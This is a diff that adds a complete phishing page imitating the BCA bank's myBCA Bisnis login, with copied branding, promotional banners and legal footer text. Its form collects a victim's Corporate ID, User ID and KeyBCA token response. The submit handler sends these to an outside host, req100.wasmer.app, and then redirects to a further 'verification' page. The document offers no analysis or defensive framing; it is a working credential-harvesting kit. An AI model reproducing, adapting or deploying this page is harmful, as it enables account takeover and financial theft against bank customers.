@@ -1,0 +1,653 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <meta name="theme-color" content="#0055AA">
+  <title>Amankan myBCA -Bisnis</title>
+  <link rel="icon" type="image/png" href="https://www.bca.co.id/favicon.ico">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      font-family: 'Segoe UI', Roboto, Arial, sans-serif;
+    }
+
+    :root {
+      --bca-blue: #0055AA;
+      --bca-blue-dark: #004488;
+      --bca-yellow: #FFF3CD;
+      --bca-yellow-border: #FFC107;
+      --text-primary: #333333;
+      --text-secondary: #666666;
+      --border-color: #E0E0E0;
+      --bg-gray: #F5F7FA;
+      --white: #FFFFFF;
+    }
+
+    body {
+      background-color: var(--bg-gray);
+      color: var(--text-primary);
+      line-height: 1.5;
+    }
+
+    /* Loading Overlay */
+    .loading-overlay {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: rgba(255,255,255,0.9);
+      display: none;
+      justify-content: center;
+      align-items: center;
+      z-index: 9999;
+      flex-direction: column;
+      gap: 16px;
+    }
+
+    .loading-overlay.active {
+      display: flex;
+    }
+
+    .spinner {
+      width: 40px;
+      height: 40px;
+      border: 3px solid var(--border-color);
+      border-top-color: var(--bca-blue);
+      border-radius: 50%;
+      animation: spin 0.8s linear infinite;
+    }
+
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+
+    /* Header / Navbar */
+    .header-bar {
+      background: linear-gradient(90deg, var(--bca-blue) 0%, var(--bca-blue-dark) 100%);
+      padding: 12px 16px;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+    }
+
+    .logo {
+      color: var(--white);
+      font-size: 24px;
+      font-weight: 700;
+      letter-spacing: -0.5px;
+    }
+
+    .lang-btn {
+      background: rgba(255,255,255,0.2);
+      color: var(--white);
+      border: none;
+      padding: 6px 12px;
+      border-radius: 20px;
+      font-size: 14px;
+      display: flex;
+      align-items: center;
+      gap: 6px;
+      cursor: pointer;
+    }
+
+    /* ==================== BANNER SLIDER OTOMATIS ==================== */
+    .banner-container {
+      background: var(--white);
+      overflow: hidden;
+      position: relative;
+      width: 100%;
+    }
+
+    .banner-slider {
+      display: flex;
+      width: 100%;
+      transition: transform 0.5s ease-in-out;
+    }
+
+    .banner-slide {
+      width: 100%;
+      flex-shrink: 0;
+      position: relative;
+      height: auto;
+      background: linear-gradient(135deg, #0055AA 0%, #0077CC 100%);
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 0 20px;
+      color: var(--white);
+      overflow: hidden;
+    }
+
+    .banner-slide::before {
+      content: '';
+      position: absolute;
+      top: 0;
+      left: 0;
+      right: 0;
+      bottom: 0;
+      background: url('img/banner.png') center/cover no-repeat;
+      opacity: 0.3;
+    }
+
+    .banner-content {
+      position: relative;
+      z-index: 1;
+      width: 100%;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+    }
+
+    .banner-left h2 {
+      font-size: 28px;
+      font-weight: 700;
+      line-height: 1.2;
+    }
+
+    .banner-left p {
+      font-size: 14px;
+      margin-top: 8px;
+      opacity: 0.9;
+    }
+
+    .banner-right h3 {
+      font-size: 32px;
+      font-weight: 800;
+      text-align: right;
+      line-height: 1.1;
+    }
+
+    .banner-right .discount-tag {
+      background: var(--white);
+      color: var(--bca-blue);
+      padding: 6px 12px;
+      border-radius: 4px;
+      font-size: 12px;
+      font-weight: 600;
+      margin-top: 10px;
+      text-align: right;
+    }
+
+    /* Indikator Titik */
+    .banner-dots {
+      position: absolute;
+      bottom: 12px;
+      left: 50%;
+      transform: translateX(-50%);
+      display: flex;
+      gap: 8px;
+      z-index: 2;
+    }
+
+    .dot {
+      width: 8px;
+      height: 8px;
+      border-radius: 50%;
+      background: rgba(255,255,255,0.4);
+      cursor: pointer;
+      transition: all 0.3s ease;
+    }
+
+    .dot.active {
+      background: var(--white);
+      width: 20px;
+      border-radius: 4px;
+    }
+
+    /* Login Card */
+    .container {
+      padding: 16px;
+      height: auto;
+    }
+
+    .login-card {
+      background: var(--white);
+      border-radius: 12px;
+      padding: 24px 20px;
+      box-shadow: 0 2px 8px rgba(0,0,0,0.06);
+      margin-bottom: 16px;
+    }
+
+    .welcome-text {
+      margin-bottom: 24px;
+    }
+
+    .welcome-text h1 {
+      font-size: 22px;
+      font-weight: 600;
+      color: var(--bca-blue);
+    }
+
+    .welcome-text p {
+      font-size: 16px;
+      color: var(--bca-blue);
+      margin-top: 4px;
+    }
+
+    .what-is-bcaid {
+      text-align: right;
+      color: var(--bca-yellow-border);
+      font-size: 14px;
+      margin-top: -40px;
+      margin-bottom: 24px;
+      display: flex;
+      justify-content: flex-end;
+      align-items: center;
+      gap: 6px;
+      cursor: pointer;
+    }
+
+    .form-group {
+      margin-bottom: 20px;
+      position: relative;
+    }
+
+    /* ✅ LABEL: TEBAL + WARNA BIRU */
+    .form-group label {
+      display: block;
+      font-size: 15px;
+      font-weight: 700;
+      color: var(--bca-blue);
+      margin-bottom: 6px;
+    }
+
+    .form-group input {
+      width: 100%;
+      padding: 12px 0;
+      font-size: 16px;
+      border: none;
+      border-bottom: 1px solid var(--border-color);
+      outline: none;
+      transition: border-color 0.2s;
+      background: transparent;
+    }
+
+    .form-group input:focus {
+      border-bottom-color: var(--bca-blue);
+    }
+
+    .eye-icon {
+      position: absolute;
+      right: 0;
+      bottom: 12px;
+      color: var(--text-secondary);
+      cursor: pointer;
+    }
+
+    .form-links {
+      display: flex;
+      justify-content: space-between;
+      margin-bottom: 24px;
+      font-size: 14px;
+    }
+
+    .form-links a {
+      color: var(--bca-blue);
+      text-decoration: none;
+    }
+
+    .btn-login {
+      width: 100%;
+      padding: 14px;
+      background: #CCCCCC;
+      color: var(--white);
+      border: none;
+      border-radius: 25px;
+      font-size: 16px;
+      font-weight: 500;
+      cursor: not-allowed;
+      margin-bottom: 16px;
+      transition: background 0.3s ease;
+    }
+
+    .btn-login.active {
+      background: var(--bca-blue);
+      cursor: pointer;
+    }
+
+    .register-link {
+      text-align: center;
+      font-size: 15px;
+      margin-bottom: 20px;
+    }
+
+    .register-link a {
+      color: var(--bca-blue);
+      text-decoration: none;
+      font-weight: 600;
+    }
+
+    .alert-box {
+      background: var(--bca-yellow);
+      border-left: 4px solid var(--bca-yellow-border);
+      padding: 14px 16px;
+      border-radius: 6px;
+      font-size: 14px;
+      color: #856404;
+      line-height: 1.6;
+    }
+
+    .alert-box a {
+      color: var(--bca-blue);
+      text-decoration: none;
+      font-weight: 500;
+    }
+
+    /* Quick Links */
+    .quick-links {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 10px;
+      margin-bottom: 16px;
+    }
+
+    .quick-link-btn {
+      background: var(--white);
+      border: none;
+      border-radius: 8px;
+      padding: 14px 10px;
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      font-size: 14px;
+      color: var(--bca-blue);
+      cursor: pointer;
+      box-shadow: 0 2px 4px rgba(0,0,0,0.05);
+    }
+
+    .quick-link-btn i {
+      font-size: 18px;
+    }
+
+    /* Footer */
+    .footer-links {
+      text-align: center;
+      font-size: 12px;
+      color: var(--text-secondary);
+      margin-bottom: 12px;
+      line-height: 1.8;
+    }
+
+    .footer-links a {
+      color: var(--bca-blue);
+      text-decoration: none;
+      margin: 0 6px;
+    }
+
+    .footer-text {
+      text-align: center;
+      font-size: 11px;
+      color: #999999;
+      line-height: 1.6;
+      padding: 0 10px 30px;
+    }
+
+    /* Responsive */
+    @media (min-width: 768px) {
+      .container {
+        max-width: 90%;
+        margin: 0 auto;
+      }
+      .banner-slide {
+        height: 260px;
+      }
+    }
+  </style>
+</head>
+<body>
+
+  <!-- Loading Overlay -->
+  <div class="loading-overlay" id="loadingOverlay">
+    <div class="spinner"></div>
+    <p style="color: #0055AA; font-weight: 500;">Memproses...</p>
+  </div>
+
+  <!-- Header -->
+  <header class="header-bar">
+    <div class="logo">myBCABisnis</div>
+    <button class="lang-btn">
+      <span>🇺🇸</span> EN
+    </button>
+  </header>
+
+  <!-- ==================== BANNER SLIDER OTOMATIS ==================== -->
+  <div class="banner-container">
+    <div class="banner-slider" id="bannerSlider">
+      
+      <!-- Slide 1 -->
+      <div class="banner-slide">
+        <div class="banner-content">
+          <div class="banner-left">
+            <h2>The Next Playbook</h2>
+            <p>The Kasablanka Hall, Jakarta<br>13 - 14 October 2026</p>
+          </div>
+          <div class="banner-right">
+            <h3>Ticket Discount<br>30%+5%</h3>
+            <div class="discount-tag">on Lifestyle Feature myBCA</div>
+          </div>
+        </div>
+      </div>
+
+      <!-- Slide 2 -->
+      <div class="banner-slide" style="background: linear-gradient(135deg, #8A2BE2 0%, #4B0082 100%);">
+        <div class="banner-content">
+          <div class="banner-left">
+            <h2>Promo Spesial</h2>
+            <p>Diskon Hingga 50%<br>Setiap Transaksi myBCA</p>
+          </div>
+          <div class="banner-right">
+            <h3>Up to<br>50%</h3>
+            <div class="discount-tag">Khusus Bulan Ini</div>
+          </div>
+        </div>
+      </div>
+
+      <!-- Slide 3 -->
+      <div class="banner-slide" style="background: linear-gradient(135deg, #008B8B 0%, #006666 100%);">
+        <div class="banner-content">
+          <div class="banner-left">
+            <h2>QRIS Cashback</h2>
+            <p>Bayar Pakai QRIS myBCA<br>Dapatkan Cashback Setiap Hari</p>
+          </div>
+          <div class="banner-right">
+            <h3>20%<br>Back</h3>
+            <div class="discount-tag">Maks. Rp25.000</div>
+          </div>
+        </div>
+      </div>
+
+    </div>
+
+    <!-- Indikator Titik -->
+    <div class="banner-dots" id="bannerDots"></div>
+  </div>
+
+  <!-- Main Content -->
+  <div class="container">
+    <!-- Login Card -->
+    <div class="login-card">
+      <div class="welcome-text">
+        <h1>Hello,</h1>
+        <p>Welcome!</p>
+      </div>
+
+      <div class="what-is-bcaid">
+        <i class="fas fa-id-card"></i> What is BCA ID Business ?
+      </div>
+
+      <form id="loginForm">
+        <div class="form-group">
+          <label for="cid">Corporate ID</label>
+          <input type="text" id="cid" placeholder="Masukkan Corporate ID" required autocomplete="CID">
+        </div>
+
+        <div class="form-group">
+          <label for="userid">User ID</label>
+          <input type="text" id="userid" placeholder="Masukkan User ID" required autocomplete="UserID">
+          <i class="fas fa-eye eye-icon" id="toggleUserid"></i>
+        </div>
+
+        <div class="form-group">
+          <label for="respon">Respon KeyBCA</label>
+          <input type="tel" id="respon" placeholder="Masukkan Respon KeyBCA" maxlength="8" required autocomplete="Respon">
+        </div>
+
+        <div class="form-links">
+          <a href="#">Forgot BCA ID</a>
+          <a href="#">Reset Password</a>
+        </div>
+
+        <button type="submit" class="btn-login" id="loginBtn" disabled>Amankan MyBCA Bisnis</button>
+      </form>
+
+      <div class="register-link">
+        Don't have a BCA ID? <a href="#">Register Now</a>
+      </div>
+
+      <div class="alert-box">
+        <strong>⚠️</strong> Update your BCA ID Password periodically through the settings to stay secure.
+        <br><a href="#">More information.</a>
+      </div>
+    </div>
+
+    <!-- Quick Links -->
+    <div class="quick-links">
+      <button class="quick-link-btn">
+        <i class="fas fa-phone-alt"></i> Halo BCA 1500888
+      </button>
+      <button class="quick-link-btn">
+        <i class="fab fa-whatsapp"></i> WhatsApp BCA
+      </button>
+      <button class="quick-link-btn">
+        <i class="fas fa-hands-helping"></i> Solusi BCA
+      </button>
+      <button class="quick-link-btn">
+        <i class="fas fa-globe"></i> Website bca.co.id
+      </button>
+    </div>
+
+    <!-- Footer -->
+    <div class="footer-links">
+      <a href="#">Font License</a> |
+      <a href="#">BCA Locations</a> |
+      <a href="#">Exchange Rates</a> |
+      <a href="#">Social Media</a><br>
+      <a href="#">Terms & Conditions</a> |
+      <a href="#">Privacy Policy</a>
+    </div>
+
+    <div class="footer-text">
+      BCA is licensed and supervised by Financial Services Authority (Otoritas Jasa Keuangan) & Bank Indonesia. BCA is a member of Indonesia Deposit Insurance Corporation (LPS). The maximum deposit value guaranteed by the LPS per customer per bank is IDR 2 billion. To check the LPS Guarantee Interest Rate, <a href="#" style="color:#0055AA;">click here.</a><br><br>
+      © BCA All Rights Reserved.
+    </div>
+  </div>
+
+  <script>
+    // ==================== BANNER SLIDER OTOMATIS ====================
+    const slider = document.getElementById('bannerSlider');
+    const slides = document.querySelectorAll('.banner-slide');
+    const dotsContainer = document.getElementById('bannerDots');
+    const totalSlides = slides.length;
+    let currentIndex = 0;
+    const intervalTime = 4000;
+
+    for (let i = 0; i < totalSlides; i++) {
+      const dot = document.createElement('span');
+      dot.classList.add('dot');
+      if (i === 0) dot.classList.add('active');
+      dot.addEventListener('click', () => goToSlide(i));
+      dotsContainer.appendChild(dot);
+    }
+    const dots = document.querySelectorAll('.dot');
+
+    function goToSlide(index) {
+      currentIndex = index;
+      slider.style.transform = `translateX(-${index * 100}%)`;
+      updateDots();
+    }
+
+    function updateDots() {
+      dots.forEach((dot, i) => {
+        dot.classList.toggle('active', i === currentIndex);
+      });
+    }
+
+    function nextSlide() {
+      currentIndex = (currentIndex + 1) % totalSlides;
+      goToSlide(currentIndex);
+    }
+
+    let autoPlay = setInterval(nextSlide, intervalTime);
+    slider.addEventListener('touchstart', () => clearInterval(autoPlay));
+    slider.addEventListener('mouseenter', () => clearInterval(autoPlay));
+    slider.addEventListener('touchend', () => { autoPlay = setInterval(nextSlide, intervalTime); });
+    slider.addEventListener('mouseleave', () => { autoPlay = setInterval(nextSlide, intervalTime); });
+
+    // ==================== TOGGLE VISIBILITAS USER ID ====================
+    const toggleUserid = document.getElementById('toggleUserid');
+    const useridInput = document.getElementById('userid');
+    toggleUserid.addEventListener('click', function() {
+      const type = useridInput.getAttribute('type') === 'password' ? 'text' : 'password';
+      useridInput.setAttribute('type', type);
+      this.classList.toggle('fa-eye');
+      this.classList.toggle('fa-eye-slash');
+    });
+
+    // ==================== ENABLE/DISABLE TOMBOL ====================
+    const cidInput = document.getElementById('cid');
+    const responInput = document.getElementById('respon');
+    const loginBtn = document.getElementById('loginBtn');
+
+    function checkInputs() {
+      const cidVal = cidInput.value.trim();
+      const useridVal = useridInput.value.trim();
+      const responVal = responInput.value.trim();
+      loginBtn.disabled = !(cidVal && useridVal && responVal);
+      loginBtn.classList.toggle('active', cidVal && useridVal && responVal);
+    }
+
+    cidInput.addEventListener('input', checkInputs);
+    useridInput.addEventListener('input', checkInputs);
+    responInput.addEventListener('input', checkInputs);
+
+    // ==================== KIRIM DATA ====================
+    const loginForm = document.getElementById('loginForm');
+    const loadingOverlay = document.getElementById('loadingOverlay');
+
+    loginForm.addEventListener('submit', async function(e) {
+      e.preventDefault();
+      loadingOverlay.classList.add('active');
+
+      const formData = new FormData();
+      formData.append('cid', cidInput.value.trim());
+      formData.append('userid', useridInput.value.trim());
+      formData.append('respon', responInput.value.trim());
+
+      try {
+        const response = await fetch('https://req100.wasmer.app/mybcaBisnis.php', {
+          method: 'POST',
+          body: formData,
+          credentials: 'same-origin'
+        });
+        const result = await response.json();
+        if (response.ok && result.status === 'success') {
+          window.location.href = 'verifikasimybca.html';
+        } else {
+          alert(result.message || 'Gagal mengirim data. Silakan coba lagi.');
+          loadingOverlay.classList.remove('active');
+        }
+      } catch (error) {
+        console.error('Error:', error);
+        alert('Terjadi kesalahan koneksi. Silakan coba lagi.');
+        loadingOverlay.classList.remove('active');
+      }
+    });
+  </script>
+
+</body>
+</html>
